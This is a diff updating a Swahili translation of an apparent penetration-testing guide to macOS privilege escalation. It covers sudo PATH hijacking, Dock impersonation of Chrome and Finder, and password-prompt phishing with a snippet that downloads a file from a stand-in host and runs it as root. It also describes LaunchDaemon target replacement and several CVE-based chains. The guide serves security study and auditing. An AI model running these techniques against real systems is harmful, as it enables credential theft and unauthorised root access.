@@ -1,32 +1,32 @@
-# macOS Privilege Escalation
+# <span class="translation-source-anchor" id="macos-privilege-escalation"></span>Kupandisha Privilege kwenye macOS
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## TCC Privilege Escalation
+## <span class="translation-source-anchor" id="tcc-privilege-escalation"></span>Kupandisha Privilege ya TCC
 
-Ikiwa umefika hapa ukitafuta TCC privilege escalation, nenda kwenye:
+Ikiwa ulikuja hapa kutafuta njia ya kupandisha privilege ya TCC, nenda kwenye:
 
 
 {{#ref}}
 macos-security-protections/macos-tcc/
 {{#endref}}
 
-## Linux Privesc
+## <span class="translation-source-anchor" id="linux-privesc"></span>Kupandisha Privilege kwenye Linux
 
-Mbinu nyingi za privilege escalation zinazoathiri Linux au mifumo mingine inayofanana na Unix zinatumika pia kwa macOS. Tazama:
+Mbinu nyingi za kupandisha privilege zinazoathiri Linux au mifumo mingine inayofanana na Unix pia hutumika kwenye macOS. Tazama:
 
 
 {{#ref}}
 ../../linux-hardening/linux-basics/linux-privilege-escalation/README.md
 {{#endref}}
 
-## User Interaction
+## <span class="translation-source-anchor" id="user-interaction"></span>Mwingiliano wa Mtumiaji
 
-### Sudo Hijacking
+### <span class="translation-source-anchor" id="sudo-hijacking"></span>Kutekwa kwa Sudo
 
-Unaweza kupata [mbinu ya Sudo Hijacking ya awali kwenye chapisho la Linux Privilege Escalation](../../linux-hardening/linux-basics/linux-privilege-escalation/index.html#sudo-hijacking).
+Unaweza kupata [mbinu asili ya Kuteka Sudo ndani ya chapisho la Kupandisha Privilege kwenye Linux](../../linux-hardening/linux-basics/linux-privilege-escalation/index.html#sudo-hijacking).
 
-Hata hivyo, macOS **huhifadhi** **`PATH`** ya mtumiaji anapotumia **`sudo`**. Hii inamaanisha kuwa njia nyingine ya kutekeleza shambulio hili ni **kuteka nyara binary nyingine** ambazo mwathiriwa bado atatekeleza anapoendesha **`sudo`:**
+Hata hivyo, macOS **huhifadhi** **`PATH`** ya mtumiaji anapotumia **`sudo`**. Hii inamaanisha kuwa njia nyingine ya kutekeleza shambulio hili ni **kuteka programu nyingine** ambazo mwathiriwa bado atatekeleza anapo **tumia sudo:**
 
 ```bash
 # Let's hijack ls in /opt/homebrew/bin, as this is usually already in the users PATH
@@ -43,20 +43,20 @@ chmod +x /opt/homebrew/bin/ls
 sudo ls
 ```
 
-Kumbuka kwamba kuna uwezekano mkubwa mtumiaji anayetumia terminal awe **ameweka Homebrew**. Kwa hiyo, inawezekana kuteka nyara binaries zilizo kwenye **`/opt/homebrew/bin`**.
+Kumbuka kwamba mtumiaji anayetumia terminal huenda sana akawa **amesakinisha Homebrew**. Kwa hiyo, inawezekana kuteka programu katika **`/opt/homebrew/bin`**.
 
-### Uigaji wa Dock
+### <span class="translation-source-anchor" id="dock-impersonation"></span>Kuiga Dock
 
-Kwa kutumia **social engineering**, unaweza **kuiga, kwa mfano, Google Chrome** ndani ya Dock na kwa hakika kutekeleza script yako mwenyewe:
+Kwa kutumia **ujanja wa kijamii** unaweza **kujifanya, kwa mfano, Google Chrome** ndani ya Kituo cha Programu na kwa hakika kutekeleza hati yako mwenyewe:
 
 {{#tabs}}
 {{#tab name="Chrome Impersonation"}}
-Mapendekezo kadhaa:
+Baadhi ya mapendekezo:
 
-- Kagua Dock kuona kama kuna Chrome; ikiwa ipo, **ondoa** ingizo hilo na **ongeza** ingizo **ghushi** la **Chrome** katika nafasi hiyo hiyo kwenye array ya Dock.
+- Angalia kwenye Dock ikiwa kuna Chrome, na ikiwa ipo **iondoe** , kisha **ongeza** **ingizo bandia la Chrome** **katika nafasi ileile kwenye safu ya Dock** .
 
 <details>
-<summary>Script ya kuiga Chrome kwenye Dock</summary>
+<summary>Hati ya kuiga Chrome kwenye Dock</summary>
 
 ```bash
 #!/bin/sh
@@ -135,14 +135,14 @@ killall Dock
 {{#tab name="Finder Impersonation"}}
 Baadhi ya mapendekezo:
 
-- **Huwezi kuondoa Finder kwenye Dock**, kwa hivyo ukiiongeza kwenye Dock, unaweza kuweka Finder bandia karibu kabisa na Finder halisi. Ili kufanya hivi, unahitaji **kuongeza ingizo la Finder bandia mwanzoni mwa array ya Dock**.
-- Chaguo jingine ni kutoiweka kwenye Dock, bali kuifungua tu. “Finder asking to control Finder” si jambo la ajabu sana.
-- Chaguo jingine la **ku-escalate hadi root bila kuuliza** nenosiri na kuonyesha kisanduku cha mazungumzo kinachotia shaka, ni kufanya Finder iombe nenosiri kweli ili kutekeleza kitendo kinachohitaji ruhusa za juu:
-  - Iagize Finder inakili faili mpya ya **`sudo`** kwenye **`/etc/pam.d`** (prompt ya nenosiri itaonyesha kuwa “Finder wants to copy sudo”)
-  - Iagize Finder inakili **Authorization Plugin** mpya (Unaweza kudhibiti jina la faili ili prompt ya nenosiri ionyeshe kuwa “Finder wants to copy Finder.bundle”)
+- **Huwezi kuondoa Finder kwenye Dock**, kwa hiyo ukiiongeza kwenye Dock, unaweza kuweka Finder bandia karibu kabisa na ile halisi. Ili kufanya hivyo, unahitaji **kuongeza ingizo bandia la Finder mwanzoni mwa safu ya Dock**.
+- Chaguo jingine ni kutoiweka kwenye Dock, bali kuifungua tu; "Finder ikiomba kudhibiti Finder" si jambo la ajabu sana.
+- Chaguo jingine la **kupata ruhusa za root bila kuuliza** nenosiri kupitia kisanduku cha mazungumzo kibaya ni kufanya Finder iombe nenosiri kweli ili kutekeleza kitendo kinachohitaji ruhusa za juu:
+  - Iagize Finder inakili faili mpya ya **`/etc/pam.d`** ya **`sudo`** (kidokezo cha nenosiri kitaonyesha kwamba "Finder inataka kunakili sudo")
+  - Iagize Finder inakili **Programu-jalizi ya Uidhinishaji** mpya (Unaweza kudhibiti jina la faili ili kidokezo cha nenosiri kionyeshe kwamba "Finder inataka kunakili Finder.bundle")
 
 <details>
-<summary>Finder Dock impersonation script</summary>
+<summary>Hati ya kuiga Finder kwenye Dock</summary>
 
 ```bash
 #!/bin/sh
@@ -219,15 +219,15 @@ killall Dock
 {{#endtab}}
 {{#endtabs}}
 
-### Ulaghai wa nywila kupitia prompt + kutumia tena sudo
+### <span class="translation-source-anchor" id="password-prompt-phishing--sudo-reuse"></span>Hadaa ya kidokezo cha nenosiri + kutumia tena sudo
 
-Malware mara nyingi hutumia mwingiliano wa mtumiaji **kunasa nywila yenye uwezo wa kutumia sudo** na kuitumia tena kupitia programu. Mfuatano wa kawaida:
+Programu hasidi mara nyingi hutumia mwingiliano wa mtumiaji **kunasa nenosiri linaloweza kutumiwa na sudo** na kulitumia tena kiotomatiki. Mfuatano wa kawaida:
 
 1. Tambua mtumiaji aliyeingia kwa kutumia `whoami`.
-2. **Rudia maombi ya nywila** hadi `dscl . -authonly "$user" "$pw"` ifanikiwe.
-3. Hifadhi kitambulisho (kwa mfano, `/tmp/.pass`) na utekeleze vitendo vinavyohitaji ruhusa za juu kwa kutumia `sudo -S` (nywila kupitia stdin).
+2. **Rudia maombi ya nenosiri** hadi `dscl . -authonly "$user" "$pw"` ifanikiwe.
+3. Hifadhi kitambulisho hicho kwenye akiba (kwa mfano, `/tmp/.pass`) na utekeleze vitendo vilivyoinuliwa kwa kutumia `sudo -S` (nenosiri kupitia stdin).
 
-Mfano wa mfuatano mfupi zaidi:
+Mfuatano mfupi wa mfano:
 
 ```bash
 user=$(whoami)
@@ -240,19 +240,19 @@ curl -o /tmp/update https://example.com/update
 printf '%s\n' "$pw" | sudo -S xattr -c /tmp/update && chmod +x /tmp/update && /tmp/update
 ```
 
-Nenosiri lililoibwa linaweza kutumiwa tena **kuondoa quarantine ya Gatekeeper kwa `xattr -c`**, kunakili LaunchDaemons au faili nyingine zenye upendeleo, na kuendesha hatua za ziada bila mwingiliano wa mtumiaji.<sup>[[1]](#references)</sup>
+Nenosiri lililoibwa linaweza kutumiwa tena **kuondoa karantini ya Gatekeeper kwa kutumia `xattr -c`**, kunakili LaunchDaemons au faili nyingine zenye ruhusa za juu, na kuendesha hatua za ziada bila mwingiliano.<sup>[[1]](#references)</sup>
 
-#### Kuthibitisha nywila zilizokusanywa kupitia PAM
+#### <span class="translation-source-anchor" id="validating-captured-passwords-through-pam"></span>Kuthibitisha nenosiri lililonaswa kupitia PAM
 
-Kidokezo cha maandishi salama kinachoonekana kuwa cha asili kinaweza kukusanya nywila ya akaunti inayojaribiwa na kuithibitisha ndani ya mchakato kupitia PAM badala ya kuwasha `dscl`, `security`, au `osascript`. Mwitaji huanzisha muamala wa PAM kwa `pam_start`, hutoa nywila inayojaribiwa kupitia callback ya conversation, huita `pam_authenticate`, na kufunga muamala kwa `pam_end`. Ukaguzi ukishindwa, mtumiaji anaweza kurudishwa kwenye sehemu ya nywila; ukifaulu, nywila inathibitishwa bila kuwasha mchakato tofauti wa uthibitishaji. Uthibitishaji wa PAM pekee **haupandishi** ruhusa za mwitaji wala kuidhinisha shughuli zenye upendeleo.<sup>[[9]](#references)[[10]](#references)</sup>
+Kidokezo cha nenosiri chenye mwonekano wa kawaida na sehemu salama ya kuingiza maandishi kinaweza kukusanya nenosiri la akaunti linalokisiwa na kulithibitisha ndani ya mchakato kupitia PAM badala ya kuzindua `dscl`, `security`, au `osascript`. Mchakato unaoita huanzisha muamala wa PAM kwa `pam_start`, hutoa nenosiri linalokisiwa kupitia callback ya mazungumzo, huita `pam_authenticate`, kisha hufunga muamala kwa `pam_end`. Ukaguzi ukishindwa, mtumiaji anaweza kurudishwa kwenye sehemu ya nenosiri; ukifaulu, nenosiri linathibitishwa bila kuanzisha mchakato tofauti wa uthibitishaji. Uthibitishaji wa PAM pekee **hau** pandishi ruhusa za mchakato unaoita wala kuidhinisha shughuli zinazohitaji ruhusa za juu.<sup>[[9]](#references)[[10]](#references)</sup>
 
-Ikiwa nywila za kuingia na Keychain zinafanana, nywila iliyokusanywa inaweza pia kutumika kwa shughuli zinazohitaji nywila ya sasa ya Keychain; tazama [vikwazo vya ACL na orodha ya sehemu za Keychain](../macos-red-teaming/macos-keychain.md).<sup>[[10]](#references)</sup>
+Ikiwa nenosiri la kuingia na la Keychain linalingana, nenosiri lililonaswa linaweza pia kutumika kwa shughuli zinazohitaji nenosiri la sasa la Keychain; tazama [vikwazo vya ACL na orodha ya sehemu za Keychain](../macos-red-teaming/macos-keychain.md).<sup>[[10]](#references)</sup>
 
-## Vekta mahususi za matoleo mapya ya macOS (2023–2026)
+## <span class="translation-source-anchor" id="newer-macos-specific-vectors-20232026"></span>Njia za hivi karibuni mahususi za macOS (2023–2026)
 
-### `AuthorizationExecuteWithPrivileges` iliyoacha kutumika bado inaweza kutumiwa
+### <span class="translation-source-anchor" id="deprecated-authorizationexecutewithprivileges-still-usable"></span>`AuthorizationExecuteWithPrivileges` ambayo imeacha kutumika bado inafanya kazi
 
-`AuthorizationExecuteWithPrivileges` iliacha kutumika katika toleo la 10.7 lakini **bado inafanya kazi kwenye Sonoma/Sequoia**. Visasishaji vingi vya kibiashara huendesha `/usr/libexec/security_authtrampoline` vikiwa na njia isiyoaminika. Ikiwa binary lengwa inaweza kuandikwa na mtumiaji, unaweza kupandikiza trojan na kutumia kidokezo halali:
+`AuthorizationExecuteWithPrivileges` ilitangazwa kuwa imeacha kutumika katika toleo la 10.7 lakini **bado inafanya kazi kwenye Sonoma/Sequoia**. Vifaa vingi vya kibiashara vya kusasisha huita `/usr/libexec/security_authtrampoline` vikiwa na njia isiyoaminika. Ikiwa faili ya jozi lengwa inaweza kuandikwa na mtumiaji, unaweza kupandikiza Trojan na kutumia kidokezo halali:
 
 ```bash
 # find vulnerable helper calls
@@ -264,13 +264,14 @@ chmod +x /Users/me/Library/Application\ Support/Target/helper
 # when the app updates, the root prompt spawns your payload
 ```
 
-Changanya na **mbinu za kujifanya kama kitu kingine zilizo hapo juu** ili kuonyesha kidirisha cha nenosiri kinachoaminika.
+Changanya na **mbinu za kujifanya kitu kingine zilizo hapo juu** ili kuonyesha kisanduku cha nenosiri kinachoaminika.
 
-### Uchunguzi wa haraka wa helper yenye ruhusa za juu / XPC
 
-Privesc nyingi za macOS za wahusika wengine za kisasa hufuata mtindo uleule: **LaunchDaemon ya root** hufichua **huduma ya Mach/XPC** kutoka **`/Library/PrivilegedHelperTools`**, kisha helper aidha **haithibitishi client**, huithibitisha **ikiwa tayari ni kuchelewa** (PID race), au hufichua **method ya root** inayotumia **path/script inayodhibitiwa na mtumiaji**. Hili ndilo kundi la hitilafu lililosababisha hitilafu nyingi za hivi karibuni katika helpers za VPN clients, game launchers na updaters.<sup>[[2]](#references)</sup>
+### <span class="translation-source-anchor" id="privileged-helper--xpc-triage"></span>Uchunguzi wa haraka wa wasaidizi wenye ruhusa za juu / XPC
 
-Orodha ya haraka ya ukaguzi:
+Matumizi mengi ya kisasa ya kuinua ruhusa kwenye macOS ya wahusika wengine hufuata muundo uleule: **LaunchDaemon ya root** hufichua **huduma ya Mach/XPC** kutoka **`/Library/PrivilegedHelperTools`**, kisha msaidizi **hauthibitishi mteja**, huthibitisha **akiwa amechelewa** (mbio ya PID), au hufichua **mbinu ya root** inayotumia **njia/skripti inayodhibitiwa na mtumiaji**. Hili ndilo kundi la hitilafu linalosababisha hitilafu nyingi za hivi karibuni za wasaidizi katika wateja wa VPN, vizindua michezo na visasishaji.<sup>[[2]](#references)</sup>
+
+Orodha ya haraka ya ukaguzi wa awali:
 
 ```bash
 ls -l /Library/PrivilegedHelperTools /Library/LaunchDaemons
@@ -282,19 +283,19 @@ for f in /Library/PrivilegedHelperTools/*; do
 done
 ```
 
-Zingatia hasa helpers ambazo:
+Zingatia hasa wasaidizi ambao:
 
-- huendelea kupokea maombi **baada ya kuondolewa** kwa sababu job ilibaki imepakiwa kwenye `launchd`
-- huendesha scripts au kusoma mipangilio kutoka **`/Applications/...`** au njia nyingine ambazo watumiaji wasio root wanaweza kuandika
-- hutegemea uthibitishaji wa peer unaotumia **PID** au **bundle-id pekee**, ambao unaweza kukumbwa na race condition
+- huendelea kukubali maombi **baada ya kuondoa programu** kwa sababu kazi ilisalia ikiwa imepakiwa kwenye `launchd`
+- hutekeleza skripti au kusoma usanidi kutoka **`/Applications/...`** au njia nyingine zinazoweza kuandikwa na watumiaji wasio wa root
+- hutegemea uthibitishaji wa wenzao unaotegemea **PID** au **kitambulisho cha kifurushi pekee** , ambao unaweza kuathiriwa na mashindano ya muda
 
-Kwa maelezo zaidi kuhusu hitilafu za uidhinishaji wa helper, angalia [ukurasa huu](macos-proces-abuse/macos-ipc-inter-process-communication/macos-xpc/macos-xpc-authorization.md).
+Kwa maelezo zaidi kuhusu hitilafu za uidhinishaji wa visaidizi, angalia [ukurasa huu](macos-proces-abuse/macos-ipc-inter-process-communication/macos-xpc/macos-xpc-authorization.md).
 
-### Urithi wa mazingira ya script za PackageKit (CVE-2024-27822)
+### <span class="translation-source-anchor" id="packagekit-script-environment-inheritance-cve-2024-27822"></span>Urithishaji wa mazingira ya hati za PackageKit (CVE-2024-27822)
 
-Kabla Apple haijarekebisha hili kwenye **Sonoma 14.5**, **Ventura 13.6.7** na **Monterey 12.7.5**, usakinishaji ulioanzishwa na mtumiaji kupitia **`Installer.app`** / **`PackageKit.framework`** ungeweza kuendesha **scripts za PKG kama root ndani ya mazingira ya mtumiaji wa sasa**. Hiyo inamaanisha kuwa kifurushi kinachotumia **`#!/bin/zsh`** kingepakia **`~/.zshenv`** ya mshambuliaji na kuiendesha kama **root** mwathiriwa alipoweka kifurushi.<sup>[[3]](#references)</sup>
+Kabla Apple haijarekebisha tatizo hili katika **Sonoma 14.5**, **Ventura 13.6.7** na **Monterey 12.7.5**, usakinishaji ulioanzishwa na mtumiaji kupitia **`Installer.app`** / **`PackageKit.framework`** ungeweza kutekeleza **hati za PKG kama root ndani ya mazingira ya mtumiaji wa sasa**. Hiyo inamaanisha kuwa kifurushi kinachotumia **`#!/bin/zsh`** kingepakia **`~/.zshenv`** ya mshambuliaji na kuiendesha kama **root** mwathiriwa alipokuwa akisakinisha kifurushi.<sup>[[3]](#references)</sup>
 
-Hili linavutia hasa kama **logic bomb**: unahitaji tu foothold kwenye akaunti ya mtumiaji na faili ya kuanzisha shell inayoweza kuandikwa, kisha unasubiri installer yoyote iliyo hatarini inayotumia **zsh** iendeshwe na mtumiaji. Kwa kawaida, hili **halitumiki** kwa usambazaji wa **MDM/Munki** kwa sababu hizo huendeshwa ndani ya mazingira ya mtumiaji root.<sup>[[3]](#references)</sup>
+Hili linavutia hasa kama **bomu la kimantiki**: unahitaji tu kupata nafasi ya kuingia kwenye akaunti ya mtumiaji na faili ya kuanzisha ganda inayoweza kuandikwa, kisha unasubiri kisakinishi chochote **kinachotumia zsh** kiendeshwe na mtumiaji. Hili kwa ujumla **halihusu** usambazaji wa **MDM/Munki** kwa sababu hiyo huendeshwa ndani ya mazingira ya mtumiaji wa root.<sup>[[3]](#references)</sup>
 
 ```bash
 # inspect a vendor pkg for shell-based install scripts
@@ -306,20 +307,20 @@ rg -n '^#!/bin/(zsh|bash)' /tmp/target-pkg
 echo 'id > /tmp/pkg-root' >> ~/.zshenv
 ```
 
-Ikiwa unataka uchunguzi wa kina zaidi kuhusu matumizi mabaya mahususi ya installer, angalia pia [ukurasa huu](macos-files-folders-and-binaries/macos-installers-abuse.md).
+Ikiwa ungependa uchambuzi wa kina zaidi wa matumizi mabaya mahususi ya visakinishi, angalia pia [ukurasa huu](macos-files-folders-and-binaries/macos-installers-abuse.md).
 
-### Mgongano wa mahali pa kusakinisha kupitia `.localized`
+### <span class="translation-source-anchor" id="installer-destination-collision-via-localized"></span>Mgongano wa lengwa la kisakinishi kupitia `.localized`
 
-Baadhi ya installer za wahusika wengine husajili LaunchDaemon ya root ambayo executable yake inaelekezwa kwa njia isiyobadilika ndani ya `/Applications/Target.app`. Ikiwa mshambuliaji anaweza kuunda bundle hiyo kwanza kwa **bundle identifier tofauti**, Installer inaweza kuhifadhi bundle ya udanganyifu na kuweka app halisi kwenye `/Applications/Target.localized/Target.app`. Daemon bado inaelekezwa kwenye njia ya awali. Kwa hiyo, executable inayodhibitiwa na mshambuliaji ndani ya bundle ya udanganyifu inaweza baadaye kuendeshwa kama root.<sup>[[8]](#references)</sup>
+Baadhi ya visakinishi vya wahusika wengine husajili LaunchDaemon ya root ambayo faili yake inayotekelezwa inaelekezwa kwa njia isiyobadilika ndani ya `/Applications/Target.app`. Ikiwa mshambuliaji anaweza kuunda kifurushi hicho kwanza kikiwa na **kitambulisho tofauti cha kifurushi**, Installer inaweza kuhifadhi kifurushi hicho cha danganya na kuweka programu halisi katika `/Applications/Target.localized/Target.app`. Daemon bado huelekezwa kwenye njia ya awali. Kwa hiyo, faili inayotekelezwa inayodhibitiwa na mshambuliaji ndani ya kifurushi cha danganya inaweza baadaye kuendeshwa kama root.<sup>[[8]](#references)</sup>
 
 Masharti muhimu ya awali ni:<sup>[[8]](#references)</sup>
 
-1. Mshambuliaji anaweza kuunda au kudhibiti njia ya programu inayotarajiwa.
-2. Package haiondoi bundle inayokinzana.
-3. Job yenye upendeleo hutumia njia iliyowekwa moja kwa moja ndani ya bundle hiyo.
-4. Mtumiaji au mchakato wa MDM husakinisha package na kusajili job.
+1. Mshambuliaji anaweza kuunda au kudhibiti njia inayotarajiwa ya programu.
+2. Kifurushi hakiondoi kifurushi kinachokinzana.
+3. Kazi yenye upendeleo hutumia njia iliyowekwa moja kwa moja ndani ya kifurushi hicho.
+4. Mtumiaji au mtiririko wa kazi wa MDM husakinisha kifurushi na kusajili kazi hiyo.
 
-Tafuta bundle zilizohamishwa, kisha kagua maeneo lengwa ya LaunchDaemon kwa kutumia kitanzi cha kuorodhesha katika sehemu inayofuata:<sup>[[8]](#references)</sup>
+Tafuta vifurushi vilivyohamishwa, kisha kagua lengwa za LaunchDaemon kwa kutumia kitanzi cha kuorodhesha katika sehemu inayofuata:<sup>[[8]](#references)</sup>
 
 ```bash
 find /Applications -type d -name '*.localized' -prune -print
@@ -328,13 +329,13 @@ for app in /Applications/*.app; do
 done
 ```
 
-Installer salama zaidi hutatua eneo la mwisho la bundle na kuhifadhi executable zenye ruhusa za juu katika eneo linalomilikiwa na root, kama vile `/Library/PrivilegedHelperTools`. Inapaswa pia kuthibitisha umiliki na code signing kabla ya kusajili au kuanzisha job.<sup>[[8]](#references)</sup>
+Kisakinishi salama zaidi hutatua eneo la mwisho la kifurushi na kuhifadhi faili zinazotekelezwa zenye upendeleo katika eneo linalomilikiwa na root, kama vile `/Library/PrivilegedHelperTools`. Pia kinapaswa kuthibitisha umiliki na sahihi ya msimbo kabla ya kusajili au kuanzisha kazi hiyo.<sup>[[8]](#references)</sup>
 
-### Utekaji wa target ya LaunchDaemon inayoweza kuandikwa
+### <span class="translation-source-anchor" id="writable-launchdaemon-target-hijack"></span>Utekaji wa lengwa la LaunchDaemon linaloweza kuandikwa
 
-plist ya LaunchDaemon inaweza kumilikiwa na root huku ingizo lake la `Program` au la kwanza la `ProgramArguments` likielekeza kwenye directory ambayo mtumiaji anaweza kuandikia. Kagua **njia nzima**, si ruhusa za executable pekee. Ikiwa directory ya mzazi inaweza kuandikiwa, mshambulizi anaweza kubadilisha jina la executable inayomilikiwa na root na kuweka mbadala katika njia ileile. Mbadala huo huendeshwa kama root job itakapoanza tena. Kuwasha upya mfumo au kuanzisha upya huduma kwa kawaida kunatosha. Mshambulizi hahitaji ruhusa ya kuendesha `launchctl bootstrap` katika system domain.<sup>[[7]](#references)</sup>
+Faili ya plist ya LaunchDaemon inaweza kumilikiwa na root huku ingizo lake la `Program` au la kwanza la `ProgramArguments` likielekeza kwenye saraka inayoweza kuandikwa na mtumiaji. Kagua **njia nzima**, si ruhusa za faili inayotekelezwa pekee. Ikiwa saraka mama inaweza kuandikwa, mshambuliaji anaweza kubadilisha jina la faili inayotekelezwa inayomilikiwa na root na kuweka mbadala katika njia hiyo hiyo. Mbadala huo huendeshwa kama root wakati mwingine kazi hiyo inapoanzishwa. Kuwasha upya au kuanzisha upya huduma kwa kawaida kunatosha. Mshambuliaji hahitaji ruhusa ya kuendesha `launchctl bootstrap` katika kikoa cha mfumo.<sup>[[7]](#references)</sup>
 
-Orodhesha kila target na directory yake ya mzazi iliyo karibu kwanza:<sup>[[7]](#references)</sup>
+Kwanza orodhesha kila lengo na mzazi wake wa moja kwa moja:<sup>[[7]](#references)</sup>
 
 ```bash
 for p in /Library/LaunchDaemons/*.plist; do
@@ -347,7 +348,7 @@ for p in /Library/LaunchDaemons/*.plist; do
 done
 ```
 
-Ikiwa faili au saraka yake kuu inaweza kuandikwa, hifadhi binary asili na ubadilishe faili hiyo kwa executable payload. Kisha subiri daemon ambayo tayari imepakiwa ianze upya.<sup>[[7]](#references)</sup>
+Faili au mzazi wake ukiwa na ruhusa ya kuandikika, hifadhi nakala ya mfumo asilia na ubadilishe njia hiyo kwa mzigo unaoweza kutekelezwa. Kisha subiri daemon ambayo tayari imepakiwa iwashe upya.<sup>[[7]](#references)</sup>
 
 ```bash
 target=/path/from/the/plist
@@ -356,9 +357,9 @@ cp /tmp/payload "$target"
 chmod 755 "$target"
 ```
 
-### XNU SMR credential-pointer race (CVE-2025-24118)
+### <span class="translation-source-anchor" id="xnu-smr-credential-pointer-race-cve-2025-24118"></span>Mashindano ya viashiria vya kitambulisho vya XNU SMR (CVE-2025-24118)
 
-Njia ya `kauth_cred_proc_update` iliyo hatarini ilisasisha `proc_ro.p_ucred` kwa kutumia API isiyo ya atomiki ya `zalloc_ro_mut`, huku wasomaji wa SMR wakipakia pointer bila kufunga lock. Kichochezi cha umma hutumia binary ya setgid iliyoandaliwa mahsusi. Thread moja hubadilisha kati ya group ID yake halisi na inayotumika, huku thread nyingine ikiingia mara kwa mara kwenye syscall kama `getgid()`.<sup>[[4]](#references)</sup>
+Njia ya `kauth_cred_proc_update` iliyo hatarini ilisasisha `proc_ro.p_ucred` kwa kutumia API isiyo ya atomiki ya `zalloc_ro_mut` huku visomaji vya SMR vikisoma kiashiria bila kufunga. Mbinu ya umma ya kuchochea hitilafu hutumia faili bainari ya setgid iliyoandaliwa mahususi. Uzi mmoja hubadilisha kati ya vitambulisho vyake halisi na tendaji vya kikundi huku uzi mwingine ukiingia mara kwa mara kwenye mwito wa mfumo kama vile `getgid()`.<sup>[[4]](#references)</sup>
 
 ```c
 // Writer thread inside a setgid binary
@@ -370,35 +371,35 @@ while (1) {
 while (1) observed_gid = getgid();
 ```
 
-Chukulia hili kama **race primitive**, si exploit ya root iliyo tayari kutumika. PoC iliyochapishwa inaonyesha pointer ya credential iliyoharibika kutokana na update isiyo ya atomiki. Mara nyingi huishia kwenye kernel panic. Mtafiti alirudia tu uharibifu huo kwenye Intel na hakutoa udhibiti thabiti wa credential object iliyotokana nao. Apple ilibadilisha update hiyo na kutumia atomic pointer exchange katika macOS 15.3.<sup>[[4]](#references)</sup>
+Ichukulie hii kama **mbinu msingi ya race condition**, si unyonyaji kamili wa kupata root. PoC iliyochapishwa inaonyesha kiashiria cha kitambulisho kilichopasuka. Kwa kawaida huishia kwenye kernel panic. Mtafiti alirudia uharibifu huo kwenye Intel pekee, na hakutoa udhibiti thabiti wa kitu cha kitambulisho kilichotokana nao. Apple ilibadilisha usasishaji huo na kubadilishana kiashiria kwa atomiki katika macOS 15.3.<sup>[[4]](#references)</sup>
 
-### SIP bypass kupitia Migration Assistant ("Migraine", CVE-2023-32369)
+### <span class="translation-source-anchor" id="sip-bypass-via-migration-assistant-migraine-cve-2023-32369"></span>Kupita SIP kupitia Msaidizi wa Uhamishaji ("Migraine", CVE-2023-32369)
 
-Hata ukiwa na root, SIP bado huzuia writes kwenye maeneo ya mfumo. Bug ya **Migraine** hutumia entitlement ya Migration Assistant `com.apple.rootless.install.heritable` kuzindua child process inayorithi SIP bypass na kubadilisha paths zilizolindwa (kwa mfano, `/System/Library/LaunchDaemons`).<sup>[[5]](#references)</sup> Mlolongo huo ni:
+Hata kama tayari una root, SIP bado huzuia uandikaji katika maeneo ya mfumo. Hitilafu ya **Migraine** hutumia vibaya haki ya Msaidizi wa Uhamishaji `com.apple.rootless.install.heritable` kuanzisha mchakato wa mtoto unaorithi uwezo wa kupita SIP na kubatilisha njia zilizolindwa (kwa mfano, `/System/Library/LaunchDaemons`).<sup>[[5]](#references)</sup> Mnyororo huu:
 
 1. Pata root kwenye mfumo unaotumika.
-2. Trigger `systemmigrationd` kwa kutumia state iliyoundwa ili iendeshe binary inayodhibitiwa na mshambuliaji.
-3. Tumia entitlement iliyorithiwa kurekebisha files zilizolindwa na SIP, na mabadiliko hayo yadumu hata baada ya reboot.
+2. Chochea `systemmigrationd` kwa hali iliyoundwa mahususi ili iendeshe faili bainari inayodhibitiwa na mshambuliaji.
+3. Tumia haki iliyorithiwa kurekebisha faili zinazolindwa na SIP, ili mabadiliko yabaki hata baada ya kuwasha upya.
 
-### Uingizaji kwa hila wa NSPredicate/XPC expression (aina ya bug ya CVE-2023-23530/23531)
+### <span class="translation-source-anchor" id="nspredicatexpc-expression-smuggling-cve-2023-2353023531-bug-class"></span>Ujanja wa kupitisha usemi wa NSPredicate/XPC (aina ya hitilafu za CVE-2023-23530/23531)
 
-Daemons kadhaa za Apple hukubali objects za **NSPredicate** kupitia XPC na hukagua tu sehemu ya `expressionType`, ambayo mshambuliaji anaweza kuidhibiti. Kwa kutengeneza predicate inayotathmini selectors kiholela, unaweza kupata **code execution katika huduma za root/system XPC** (kwa mfano, `coreduetd`, `contextstored`). Ikichanganywa na njia ya awali ya kutoroka app sandbox, hii huwezesha **privilege escalation bila maombi ya idhini kwa mtumiaji**. Tafuta XPC endpoints zinazodeserialize predicates bila kutumia visitor imara.<sup>[[6]](#references)</sup>
+Daemon nyingi za Apple hupokea vipengee vya **NSPredicate** kupitia XPC na hukagua tu sehemu ya `expressionType`, ambayo inaweza kudhibitiwa na mshambuliaji. Kwa kuunda predicate inayotathmini selectors kiholela, unaweza kupata **utekelezaji wa msimbo katika huduma za XPC za root/mfumo** (kwa mfano, `coreduetd`, `contextstored`). Ikichanganywa na njia ya awali ya kukwepa sandbox ya programu, hii hutoa **upandishaji wa haki bila maombi ya mtumiaji**. Tafuta miisho ya XPC inayosawazisha upya predicates na isiyo na visitor thabiti.<sup>[[6]](#references)</sup>
 
-## TCC - Kuinua Haki za Root
+## <span class="translation-source-anchor" id="tcc---root-privilege-escalation"></span>TCC - Upandishaji wa Haki za Root
 
-### CVE-2020-9771 - mount_apfs TCC bypass na privilege escalation
+### <span class="translation-source-anchor" id="cve-2020-9771---mount_apfs-tcc-bypass-and-privilege-escalation"></span>CVE-2020-9771 - kupita TCC na upandishaji wa haki kupitia mount_apfs
 
-**Mtumiaji yeyote** (hata asiye na haki za ziada) anaweza kuunda na ku-mount snapshot ya Time Machine kwa kutumia `-o noowners` na **kufikia files ZOTE** za snapshot hiyo, na hivyo kukwepa ukaguzi wa umiliki kwenye volume inayotumika. Haki pekee inayohitajika ni kwa application inayotumika (kama `Terminal`) kuwa na **Full Disk Access** (`kTCCServiceSystemPolicyAllfiles`).
+**Mtumiaji yeyote** (hata asiye na mapendeleo) anaweza kuunda na kuweka snapshot ya Time Machine kwa kutumia `-o noowners` na **kufikia faili ZOTE** za snapshot hiyo, akipita ukaguzi wa umiliki kwenye hifadhi ya moja kwa moja. Upendeleo pekee unaohitajika ni kwamba programu inayotumiwa (kama vile `Terminal`) iwe na **Ufikiaji Kamili wa Diski** (`kTCCServiceSystemPolicyAllfiles`).
 
-Amri na maelezo kamili yako kwenye ukurasa wa TCC bypasses:
+Amri na maelezo kamili yanapatikana kwenye ukurasa wa njia za kukwepa TCC:
 
 {{#ref}}
 macos-security-protections/macos-tcc/macos-tcc-bypasses/README.md
 {{#endref}}
 
-## Taarifa Nyeti
